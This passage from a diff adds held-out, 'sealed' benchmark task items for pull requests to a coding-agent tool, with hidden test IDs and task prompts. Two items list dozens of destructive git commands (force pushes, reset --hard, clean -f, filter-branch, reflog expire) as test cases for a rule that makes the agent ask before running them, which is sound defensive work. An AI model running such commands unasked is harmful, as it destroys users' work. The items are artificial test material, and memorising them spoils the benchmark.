+  "prompt": "Terminal chat: a password question (e.g. an `ssh_prompt` for sudo) arrives while I have a half-typed message in the input row, so it waits. Once the message leaves the row, the password prompt doesn't take over soon enough, and my password's first letters can show on screen as ordinary text.\n\nThe moment the row is empty (no menu open), the waiting password question should take it, so the very next key is the password's first and is masked. This holds however the row was emptied:\n- Enter (the message is sent, as a steer),\n- Ctrl-U,\n- backspacing it all away (nothing is sent),\n- or without any key press, e.g. the buffer being reset by code (then the next typed key must already be masked).\n\nIt must work when the emptying key and the password arrive in one burst, such as `\\r` followed immediately by `hunter42`. No part of the password may ever be drawn, sent as a message or kept in the input history.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1048",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1048,
+  "title": "Never cut mentat's final answer inside a piece of code",
+  "base": "5c41801b14ee939e68398a2b71f229dd312ed141",
+  "reference_commit": "2f42cac633abe7a8ee3e4d24d01efaa4ee66761b",
+  "scope": [
+   "src/mentat/facts.py",
+   "src/mentat/replytext.py"
+  ],
+  "hidden_tests": [
+   "tests/test_facts.py",
+   "tests/test_replytext.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_facts.py::test_a_short_why_never_ends_inside_code tests/test_replytext.py::test_code_is_never_cut"
+  ],
+  "fail_to_pass": [
+   "tests/test_facts.py::test_a_short_why_never_ends_inside_code",
+   "tests/test_replytext.py::test_code_is_never_cut"
+  ],
+  "prompt": "mentat's final answer is sometimes cut inside a piece of code: the \". \" in `` `int(round(... * 100))` `` is taken for the end of a sentence, and long or semicolon text gets broken in the middle of code.\n\nText between backticks (single, or double) must never be split or altered. A lone unmatched backtick is just text.\n\n- Add `replytext.sentences(text) -> list[str]`, which splits into sentences this way: ``It used `int(round(... * 100))`. Now it's exact.`` gives two; ``A lone ` mark. Next one.`` gives two.\n- The short \"why\" that `facts.why` builds keeps its first three sentences, with code whole.\n- `replytext.tidy` must keep code intact: a `` `for (i = 0; i < n; i++) x; y` `` isn't turned into a list at its semicolons, and cutting one very long sentence never falls inside code, wherever the code sits near the limit.\n- `..` inside code, as in `` `git diff main..HEAD` ``, is neither \"fixed\" by `tidy` nor reported as a doubled period by `replytext.wall_problems`.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1681",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1681,
+  "title": "mentat file: look for passwords in the whole query",
+  "base": "e9abed2cd21401945933728564482694a70496dc",
+  "reference_commit": "e0aacbf2aa66d39280d8f28fc0af5532ea5fc743",
+  "scope": [
+   "src/mentat/erg/analysis.py"
+  ],
+  "hidden_tests": [
+   "tests/test_erg_analysis.py"
+  ],
+  "new_names": [
+   "_sql_secret"
+  ],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_erg_analysis.py::test_a_password_in_a_query_is_refused tests/test_erg_analysis.py::test_honest_queries_naming_passwords_pass"
+  ],
+  "fail_to_pass": [
+   "tests/test_erg_analysis.py::test_a_password_in_a_query_is_refused",
+   "tests/test_erg_analysis.py::test_honest_queries_naming_passwords_pass"
+  ],
+  "prompt": "A mentat analysis file must never hold a password, but one in a SQL query's comment gets through, e.g. `/* Password='' ; Pwd=hunter2 */` or `-- Server=fab;Password=hunter2` above the query. `check()`, `analysis.shape()` and `write()` must each raise `Bad` with \"password\" in the message.\n\nPut the query check in `analysis._sql_secret(sql: list[str]) -> bool`. It must not refuse honest queries:\n- Comments only mentioning passwords, or `Password=` with nothing after it.\n- In comments, values that are only an input or reference: `{x}` (also followed by `AND ...`), `@x`, `b.password`, `a.token = b.token`, `f.account_key = d.account_key AND ...`.\n- Columns named `pwd`/`password` in SELECT, GROUP BY, JOIN.\n- `password = {from}`, `= @@spid`, `IS NULL`, `pwd = 0`, `= ''`, `<> ''`.\n- Text literals like `'Password='`, `kind = 'password'`, `'%access_token=%'`, `REPLACE(note, 'password=', 'password=***')`.\n- Comparisons of other columns with text: `token = 'ABC'`, `'ABC' = lot_token`, `d.account_key = 'A-100'`, `rf_pwd = 'HIGH'`, `password_status = 'expired'`, `token_count = 5`.\n\n`password = @x` in the query itself is still refused by the existing \"no other @name\" error, not as a password.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr933",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 933,
+  "title": "What a worker saves from its worktree shows in Context (#901)",
+  "base": "55e394a285f0d708d715a14d78e71024960664ab",
+  "reference_commit": "64b581a692750fc90735ff957a4bc1d442b6b72a",
+  "scope": [
+   "src/mentat/context.py",
+   "src/mentat/worktree.py"
+  ],
+  "hidden_tests": [
+   "tests/test_worktrees.py"
+  ],
+  "new_names": [
+   "project_of"
+  ],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_worktrees.py::test_a_folder_outside_a_worktree_is_its_own_project tests/test_worktrees.py::test_what_a_worker_saves_from_its_worktree_is_in_the_projects_context"
+  ],
+  "fail_to_pass": [
+   "tests/test_worktrees.py::test_a_folder_outside_a_worktree_is_its_own_project",
+   "tests/test_worktrees.py::test_what_a_worker_saves_from_its_worktree_is_in_the_projects_context[]",
+   "tests/test_worktrees.py::test_what_a_worker_saves_from_its_worktree_is_in_the_projects_context[app]"
+  ],
+  "prompt": "A worker that runs in its own git worktree (under `.mentat/worktrees/`) saves notes and files to a separate context store tied to the worktree. The person and later chats never see them in Context.\n\n- A `context.Store` for a folder inside a mentat worktree must use the project's store: same directory (no second store is created), and its `\"root\"` is the project folder. This also holds when the project is a subfolder of the repo (e.g. `app/`).\n- Add `worktree.project_of(root) -> Path`: for a folder inside a mentat worktree, the matching folder of the person's project; any other folder is its own project, including `.mentat`, `.mentat/worktrees` or some `worktrees/task` folder.\n- So `note`, `save_item` and `read_saved` from a worker land in and read from the project's context.\n- An agent started in the worktree gets those notes in its system prompt. Pinned files show the worktree's version (\"Pinned file b.py:\" with the edited content); a pinned untracked file, which the worktree has no copy of, is read from the project.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1687",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1687,
+  "title": "Wafer maps leave out rows without a lot, and rounded pitches make no gaps",
+  "base": "9faeac0a9204aa3bba35908727e6b69e4fdff261",
+  "reference_commit": "e01b4a44c9ba6cf0837c7c4b719153976da69827",
+  "scope": [
+   "src/mentat/erg/chart.py",
+   "src/mentat/erg/wafer.py"
+  ],
+  "hidden_tests": [
+   "tests/test_erg_chart.py",
+   "tests/test_erg_wafer.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_erg_chart.py::test_readings_missing_part_of_the_unit_count_one_by_one tests/test_erg_wafer.py::test_rounded_pitch_near_two_or_three_has_no_extra_gaps tests/test_erg_wafer.py::test_rows_without_a_lot_are_left_out_and_counted"
+  ],
+  "fail_to_pass": [
+   "tests/test_erg_chart.py::test_readings_missing_part_of_the_unit_count_one_by_one",
+   "tests/test_erg_wafer.py::test_rounded_pitch_near_two_or_three_has_no_extra_gaps",
+   "tests/test_erg_wafer.py::test_rows_without_a_lot_are_left_out_and_counted"
+  ],
+  "prompt": "Two problems in the analysis charts.\n\n1. Group comparison that averages readings per unit (say per material_lot and wafer): readings missing any one of those columns count one by one, but the note must say so whenever there are some, naming the columns joined by \"or\": \"40 without material_lot or wafer count one by one.\" No such sentence when none are missing.\n\n2. Wafer maps:\n- Rows with a blank lot (or wafer) value, while other rows have one, get mixed in. Leave them out of the map and its numbers, and add a note among the further lines under the chart: \"Left out: 2 rows without lot.\" (\"1 row\"; several columns joined with \"or\"). No note when nothing is missing.\n- Die positions given as rounded physical coordinates, e.g. `round(2.8 * x)` so that neighbours are 2 or 3 apart, produce spurious empty columns and rows. The map of such a wafer (x, y from -14 to 14) should be 29 x 29 squares. A really missing column of dies (x = 0 absent) must still show as an empty column in the same 29 x 29.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1529",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1529,
+  "title": "mentat update --back works from a version that doesn't start",
+  "base": "b9eaa1c40523559beab22d3cde05adc493f0affc",
+  "reference_commit": "8ab68d9b10bc4a210a4bdfdd3bb080c51afa18dd",
+  "scope": [
+   "src/mentat/cli.py"
+  ],
+  "hidden_tests": [
+   "tests/test_release.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_release.py::test_a_new_mentat_that_breaks_in_its_setup_can_be_left_again"
+  ],
+  "fail_to_pass": [
+   "tests/test_release.py::test_a_new_mentat_that_breaks_in_its_setup_can_be_left_again"
+  ],
+  "prompt": "If an update installs a mentat that is broken, it's hard to get back.\n\n1. `mentat update` installs the new release, then starts it with `update --ext-only`. If that step exits non-zero, the new version may never have recorded which version it replaced, so `mentat update --back` says it knows of none. The way back must already be recorded by the old version before the new one is started. When that step fails and going back is possible, also say, with the old version number: \"... To go back to 0.2.9: mentat update --back\". The exit code stays non-zero.\n\n2. `mentat update --back` imports the page/app-entry code (`mentat.starter`). If the broken version can't even import that module, going back crashes. It should still install the previous release, just skipping the parts that need that module.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1495",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1495,
+  "title": "A pin of mentat's in the dock follows to the entry that shows",
+  "base": "f4beb2cf6f2fc888de199515313b11d4090fdf4e",
+  "reference_commit": "59ba20dbe382f459cfeee78e78d76d7ff73b138f",
+  "scope": [
+   "src/mentat/starter.py"
+  ],
+  "hidden_tests": [
+   "tests/test_starter.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_starter.py::test_a_pin_in_the_dock_follows_mentats_entry"
+  ],
+  "fail_to_pass": [
+   "tests/test_starter.py::test_a_pin_in_the_dock_follows_mentats_entry"
+  ],
+  "prompt": "On GNOME, a mentat pin in the dock disappears when mentat's visible app entry changes (e.g. the X11 entry `127.0.0.1__mentat.desktop` becomes hidden on a Wayland desktop and another of mentat's entries shows).\n\nWhen mentat writes its app entries (`starter.install`), a pinned mentat entry that is now not the visible one should be replaced, at the same position, by the one that shows. The pins are read and written with:\n`gsettings get org.gnome.shell favorite-apps`\n`gsettings set org.gnome.shell favorite-apps \"<list>\"`\n\nThe list looks like `['firefox.desktop', '127.0.0.1__mentat.desktop', 'code.desktop']`. mentat's possible entries are the X11 one and the Chromium-style `chrome-...-Default` and `msedge-...-Default` ones for it, besides the entry that shows.\n\nRules: when nothing needs changing, only `get` runs, no `set`. If mentat isn't pinned (`@as []`, or only other apps), it stays unpinned. If the visible entry is already pinned, don't add it twice (leave the list as it is). A missing `gsettings` or a timeout must not make installing fail.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1185",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1185,
+  "title": "Ask mode says that Edit mode can look things up online",
+  "base": "88237f75e7518b7b4269231d44e5ab56205c6e40",
+  "reference_commit": "a2f7166efeac1a6bbacbee0db90b4d94c21faf44",
+  "scope": [
+   "src/mentat/agent.py"
+  ],
+  "hidden_tests": [
+   "tests/test_agent.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_agent.py::test_plan_mode_hides_and_blocks_write_tools"
+  ],
+  "fail_to_pass": [
+   "tests/test_agent.py::test_plan_mode_hides_and_blocks_write_tools"
+  ],
+  "prompt": "In Ask mode (the read-only plan mode) mentat has no internet, and when a question needs something from online it doesn't tell the person that another mode could look it up.\n\nExtend the Ask-mode part of the system prompt: say this mode has no internet, and only when the answer needs something from online, the model should say what the files show and add: \"I can't look that up in Ask mode. Edit mode can.\" Otherwise it shouldn't mention it.\n\nThe system prompt must contain \"Edit mode can.\" while Ask mode is on, and must not contain it after switching out of Ask mode (`set_plan(False)`).",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1018",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1018,
+  "title": "Always ask before a git command deletes a branch or throws away changes",
+  "base": "19842588d3f39b00dbd4ac35166018893a9897a9",
+  "reference_commit": "5a84e823a06b1b5c47a4aa3d2c534bbd81557f84",
+  "scope": [
+   "src/mentat/approvals.py"
+  ],
+  "hidden_tests": [
+   "tests/test_command_rules.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks tests/test_command_rules.py::test_git_that_deletes_nothing_can_be_remembered"
+  ],
+  "fail_to_pass": [
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git -C . reset -q --hard HEAD]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git branch --d x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git branch -M main]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git branch -f main HEAD~3]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git branch -rd o/x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout \"-f\" main]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout \".\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout '*.py']",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout --f main]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout --force x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout -B x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout -f]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout -qf main]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout .]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout :/]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout HEAD -- a.py]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout HEAD .]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout HEAD src/a.py]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout a.py]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout src/]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git clean \"-fd\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git clean --f]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git clean --force]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git clean -q -f]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git commit --am -m x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git commit -an -m x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git commit -m 'a;b' && git push origin :b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git commit -n -m x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push \"--delete\" origin b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push '-f' origin main]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push --delete origin b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push --m]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push --mirror]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push --prune origin]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push -d origin b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push -fu origin b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push -o \"a;b\" --delete origin b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push -q --del origin b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push origin \"\":b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push origin \"+main\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push origin \":b\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push origin --delete b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push origin :\"b\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push origin :b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git push origin \\\\:b]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git reset \"--hard\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git reset --merge]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git reset -q --hard]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git reset HEAD~1 --hard]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git switch --discard-changes x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git switch -C x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git switch -f x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git tag --d v1]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git tag -d v1]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git tag -f v1]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git update-ref -d refs/heads/x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git worktree remove --f x]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git worktree remove --force x]",
+   "tests/test_command_rules.py::test_git_that_deletes_nothing_can_be_remembered[git commit -m \"Say -n and --amend\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_nothing_can_be_remembered[git push && tail -f log]",
+   "tests/test_command_rules.py::test_git_that_deletes_nothing_can_be_remembered[git push 2>&1 | tail -f]"
+  ],
+  "prompt": "A remembered \"always allow\" (e.g. for `git push`) lets git commands that destroy things run unasked. `agent.always_ask_reason(cmd)` must return a non-empty reason (so \"project\" isn't offered) for:\n- push: forced (`--force`, `--force-with-lease=..`, `-fu`, `+main`), deleting (`--delete`, `--del`, `-d`, `:b`), `--mirror`, `--prune`\n- branch `-D`, `-rd`, `--delete`, `-f`, `-M`, `-C`; tag `-d`, `-f`; `update-ref`; `worktree remove --force`\n- `reset --hard`/`--merge`; `clean -f`, `-fd`, `--force`\n- checkout `-f`, `-qf`, `--force`, `-B`, `--`, `.`, `:/`, or a path (ending `/`, with `*`, or an extension like `a.py`); switch `-f`, `-C`, `--discard-changes`\n- commit `--amend`, `-n`, `-an`\n\nAlso with shortened long options (`--am`, `--d`, `--f`, `--m`), quoted or escaped arguments (`\"--delete\"`, `origin \"\":b`, `\\:b`), options anywhere (`git -C . reset -q --hard HEAD`), after `2>&1`, `>&2` or a quoted `;`.\n\nMust stay empty: commit/tag messages mentioning flags (`-m \"Say -n and --amend\"`, `-mnote`), `git push 2>&1 | tail -f`, `echo push --force` chained after git, branch names like `feature-f`, `fix/f`, refspecs `HEAD:fix/x`, `main:main`, `--dry-run`, `--set-upstream`, `--follow-tags`, `checkout -b/-t`, `switch -c`, `clean -n`, `branch -vv/--contains/--format`, `log -d`, plain `worktree remove x`, `reset --soft`.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1671",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1671,
+  "title": "Let a list of changes lay out the page of its new chart itself",
+  "base": "a0b651f4d6fda633a4915f38048791b79b8bf857",
+  "reference_commit": "7af57f911d0c4b7bf70d22b667a812024fc3ba2d",
+  "scope": [
+   "src/mentat/erg/change.py"
+  ],
+  "hidden_tests": [
+   "tests/test_erg_change.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_erg_change.py::test_a_list_that_lays_out_the_page_of_its_new_chart_itself"
+  ],
+  "fail_to_pass": [
+   "tests/test_erg_change.py::test_a_list_that_lays_out_the_page_of_its_new_chart_itself"
+  ],
+  "prompt": "In the analysis file change lists (`erg.change.change`), when a list adds a new chart (a `set` at `charts/<name>` without a `page` key) and also lays out a page containing that chart, the chart ends up placed twice: where the list put it, and again where new charts are added automatically.\n\nIf a change in the same list sets page rows that include the new chart, whether at `pages/<id>/rows` or by setting the whole page `pages/<id>`, the chart must appear only there. This holds whether the layout change comes before or after the chart in the list, and also if a page already has it in its rows.\n\nOnly rows count: setting a page's title to the chart's name (`pages/process/title` = \"slow\") is not a placement, and the new chart is still put on a page automatically (the last one). A chart change that names a `page` behaves as it does today.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1047",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1047,
+  "title": "Ask before git commands that put old files back or purge old commits",
+  "base": "500f9945e4bc35f76f4fd0d19e52e1c82ea29a9d",
+  "reference_commit": "24618025b9a625ac92115fa5bcaf6941fab0f8d7",
+  "scope": [
+   "src/mentat/approvals.py"
+  ],
+  "hidden_tests": [
+   "tests/test_command_rules.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks"
+  ],
+  "fail_to_pass": [
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[bash -c \"cd lib && git checkout HEAD Makefile\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout \"$(git merge-base a b)\" Makefile]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout --ours Makefile]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout --pathspec-from-file=list]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout -p]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout HEAD \"Makefile\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout HEAD \"my file\"]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout HEAD Makefile>out]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout HEAD Makefile]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git checkout HEAD~1 Makefile 2>&1]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git diff --quiet || { git checkout HEAD Makefile; }]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git filter-branch --all]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git filter-repo --path a]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git gc --prune=now]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git gc -q --prune]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git prune]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git read-tree -u --reset HEAD]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git reflog delete HEAD@{1}]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git reflog expire --expire=now --all]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git send-pack --force origin main]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git status && git checkout -q main LICENSE]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git submodule --quiet update --force]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git submodule deinit -f lib]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git submodule foreach 'git checkout HEAD Makefile']",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[git submodule update --init --force]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[if ! git diff --quiet; then git checkout HEAD Makefile; fi]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[time git checkout HEAD Makefile]",
+   "tests/test_command_rules.py::test_git_that_deletes_branches_or_changes_always_asks[yes | git checkout -qp HEAD]"
+  ],
+  "prompt": "More git commands that overwrite work or purge old commits run without asking when remembered. `agent.always_ask_reason(cmd)` must be non-empty for:\n\n- checkout of a file from a commit, i.e. two or more names after the options: `git checkout HEAD Makefile`, `git -C sub checkout -q main -- Makefile`, `git checkout HEAD \"my file\"`, `git checkout \"$(git merge-base a b)\" Makefile`, also with redirects, inside `if`/`{ }`/`time`, `bash -c \"...\"` or `git submodule foreach '...'`\n- checkout `-p`, `-qp`, `--ours`, `--theirs`, `--pathspec-from-file=..`\n- `submodule update --force`/`-f`, `submodule deinit -f`, `read-tree --reset`, `send-pack --force`\n- `reflog expire|delete|drop`, `gc --prune` (with or without value), `prune`, `filter-branch`, `filter-repo`\n\nMust stay empty: `checkout main` (with `2>&1`, `> out`, `&& make test`, or more lines after), `checkout $(git merge-base main fix)`, `checkout -b fix main`, `-qb`, `--track -b fix origin/main`, `--orphan pages main`, `--detach HEAD`, commit messages mentioning checkout, `submodule update --init --recursive`, `--filter=blob:none`, `reflog`, `reflog show main`, `gc`, `gc --auto`, `remote prune origin`, `fetch --prune`.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1702",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1702,
+  "title": "JMP converter: a function that stops when its table has no rows is read",
+  "base": "f3f6d2fd062bb2acab72f2c15529d8068bffbc1e",
+  "reference_commit": "4e381bc7e7b7380e2806016c5049eb087b5ec1e6",
+  "scope": [
+   "src/mentat/erg/jslbase.py",
+   "src/mentat/ssh.py"
+  ],
+  "hidden_tests": [
+   "tests/test_erg_jsl.py",
+   "tests/test_ssh.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_erg_jsl.py::test_a_function_that_stops_without_rows_is_read_as_if_there_were_some tests/test_ssh.py::test_a_job_that_ends_while_its_state_is_read_is_done_and_not_gone"
+  ],
+  "fail_to_pass": [
+   "tests/test_erg_jsl.py::test_a_function_that_stops_without_rows_is_read_as_if_there_were_some",
+   "tests/test_ssh.py::test_a_job_that_ends_while_its_state_is_read_is_done_and_not_gone"
+  ],
+  "prompt": "Two bugs.\n\n1. The JMP script converter gives up on a function that begins by stopping when its table is empty, e.g. `If( N Rows( dt ) == 0, Return() )` after opening `dt`, then a chart. A chart needs rows anyway, so read what follows as if there were some. Accept `N Rows` or `N Row`, and `Return`, `Return()` or `Return( 0 )`, possibly after other statements such as `Caption( \"none\" )` inside that branch.\nStill report as unread (and make no chart): comparing with another number or with `!=`, a table that isn't known, any other condition, an else branch, anything after the `Return`, or a nested `If` that returns inside it.\n\n2. `SSHManager.job_status` can report `gone` for a job that finishes while its state is being checked: its exit record appears just after mentat looked for it, and then its process is no longer there. It must report `done` with that exit code.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1138",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1138,
+  "title": "A worker's ../frontend/x is the folder beside the project, also from its worktree",
+  "base": "93231467d0037e52ef2d5e9f7d232b4f5e7319e0",
+  "reference_commit": "71bda5a2e41973df387fd029b6ee0a5af3b61182",
+  "scope": [
+   "src/mentat/workspace.py"
+  ],
+  "hidden_tests": [
+   "tests/test_worktrees.py"
+  ],
+  "new_names": [],
+  "check": [
